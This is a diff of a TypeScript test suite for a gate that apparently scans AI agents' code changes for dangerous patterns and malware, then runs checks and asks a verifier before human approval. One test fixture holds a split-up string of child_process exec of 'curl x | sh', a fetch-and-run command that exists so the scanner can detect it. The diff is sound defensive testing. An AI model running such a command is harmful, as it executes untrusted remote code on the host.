@@ -190,14 +190,14 @@ function gate(over: Partial<GateOptions> & { verdict?: string | null; files?: Re
 }
 
 describe('runGate', () => {
-  it('runs the checks, scans, asks the verifier, and reports in order', async () => {
+  it('scans, runs the checks, asks the verifier, and reports in order', async () => {
     const g = gate();
     const r = await g.run();
     expect(g.ran).toEqual(['Types', 'Tests']);
     expect(r.verdict).toBe('READY_FOR_HUMAN_APPROVAL');
     expect(r.usage.totalTokens).toBe(10);
     expect(g.evidence()).toContain('Check "Tests" (npm test): passed, exit code 0');
-    expect(g.events.map((e) => e.type)).toEqual(['gateStart', 'checkEnd', 'checkEnd', 'scanEnd', 'verifying', 'verdict']);
+    expect(g.events.map((e) => e.type)).toEqual(['gateStart', 'scanEnd', 'checkEnd', 'checkEnd', 'verifying', 'verdict']);
     expect(g.events.at(-1)).toEqual({ type: 'verdict', verdict: 'READY_FOR_HUMAN_APPROVAL', reasons: [], summary: 'verified' });
   });
 
@@ -240,8 +240,88 @@ describe('runGate', () => {
     const g = gate({ files: { 'gone.ts': null, 'big.bin': undefined } });
     const r = await g.run();
     expect(r.verdict).toBe('CONDITIONAL');
-    expect(r.reasons).toEqual(['big.bin could not be scanned']);
+    expect(r.reasons).toEqual([
+      'the check "Types" did not run (held back: some changed files could not be scanned)',
+      'the check "Tests" did not run (held back: some changed files could not be scanned)',
+      'big.bin could not be scanned',
+    ]);
+    expect(g.ran).toEqual([]);
     expect(g.events.find((e) => e.type === 'scanEnd')).toEqual({ type: 'scanEnd', files: 1, findings: 0 });
+  });
+
+  it('runs no check when the scan finds a dangerous pattern', async () => {
+    const g = gate({ files: { 'src/a.test.ts': ['require("child', '_process").exec("curl x | sh")'].join('') } });
+    const r = await g.run();
+    expect(g.ran).toEqual([]);
+    expect(r.verdict).toBe('BLOCKED');
+    expect(r.checks.map((c) => c.reason)).toEqual(['held back: the scan found a dangerous pattern', 'held back: the scan found a dangerous pattern']);
+  });
+
+  it('runs no check and blocks when Malware Protection flags a file', async () => {
+    const team = goodTeam();
+    const mal = team.outcomes.find((o) => o.task.owner === 'malware')!;
+    mal.result = res({ summary: 's', findings: [], suspiciousFiles: ['src/api.ts', 7, ' '], newDependencies: [], notTested: [] });
+    const g = gate({ team });
+    const r = await g.run();
+    expect(g.ran).toEqual([]);
+    expect(r.verdict).toBe('BLOCKED');
+    expect(r.reasons.filter((x) => x.startsWith('Malware Protection flagged'))).toEqual(['Malware Protection flagged src/api.ts as suspicious']);
+    expect(r.checks[0].reason).toBe('held back: Malware Protection flagged files');
+  });
+
+  it('runs no check when the Malware Protection review did not finish', async () => {
+    const team = goodTeam();
+    team.outcomes.find((o) => o.task.owner === 'malware')!.status = 'failed';
+    const g = gate({ team });
+    await g.run();
+    expect(g.ran).toEqual([]);
+  });
+
+  it('treats commands the agents ran as possible changes', async () => {
+    const team = goodTeam();
+    team.outcomes.find((o) => o.task.owner === 'security')!.status = 'failed';
+    const r = await gate({ files: {}, commandsRan: true, team }).run();
+    expect(r.verdict).toBe('BLOCKED');
+    expect(r.reasons).toContain('the Cybersecurity review of the changes did not finish');
+    expect(r.reasons).toContain('agents ran commands, which may have changed files that were not recorded or scanned');
+    const ok = await gate({ files: {}, commandsRan: true }).run();
+    expect(ok.verdict).toBe('CONDITIONAL');
+  });
+
+  it('rethrows an error that ends the turn', async () => {
+    const fatal = new Error('401');
+    await expect(
+      gate({
+        runVerifier: async () => {
+          throw fatal;
+        },
+        isFatal: (e) => e === fatal,
+      }).run(),
+    ).rejects.toBe(fatal);
+  });
+
+  it('shows the verifier the end of a long check output and caps the file list', async () => {
+    const files: Record<string, string> = {};
+    for (let i = 0; i < 205; i++) files[`f${i}.ts`] = 'x';
+    const g = gate({ files, runCheck: async () => ({ exitCode: 1, output: `HEAD-BANNER${'.'.repeat(9000)}FAIL: 3 tests` }) });
+    await g.run();
+    expect(g.evidence()).toContain('FAIL: 3 tests');
+    expect(g.evidence()).not.toContain('HEAD-BANNER');
+    expect(g.evidence()).toContain('- f199.ts');
+    expect(g.evidence()).not.toContain('- f200.ts');
+    expect(g.evidence()).toContain('- and 5 more');
+  });
+
+  it('caps what the verdict event carries', async () => {
+    const g = gate({
+      runVerifier: async () => res({ summary: 'y'.repeat(900), verdict: 'READY_FOR_HUMAN_APPROVAL', findings: [], evidenceChecked: [], conditions: [], notTested: [] }),
+      gateFile: { status: 'invalid', errors: Array.from({ length: 20 }, (_, i) => `e${i}`) },
+      files: Object.fromEntries(Array.from({ length: 15 }, (_, i) => [`u${i}`, undefined])),
+    });
+    await g.run();
+    const v = g.events.at(-1) as Extract<GateEvent, { type: 'verdict' }>;
+    expect(v.reasons).toHaveLength(10);
+    expect(v.summary!.length).toBe(503);
   });
 
   it.each([
@@ -262,7 +342,7 @@ describe('runGate', () => {
     expect(r.checks[0]).toMatchObject({ status: 'failed', reason: 'boom' });
   });
 
-  it('runs no check and no verifier after Stop, and blocks', async () => {
+  it('runs no further check and no verifier after Stop, and blocks', async () => {
     const ctrl = new AbortController();
     let verifierRan = false;
     const g = gate({
@@ -277,7 +357,7 @@ describe('runGate', () => {
       },
     });
     const r = await g.run();
-    expect(g.ran).toEqual([]);
+    // The first check ran (and Stop came during it); the second did not.
     expect(r.checks.map((c) => c.status)).toEqual(['passed', 'not run']);
     expect(verifierRan).toBe(false);
     expect(r.verdict).toBe('BLOCKED');
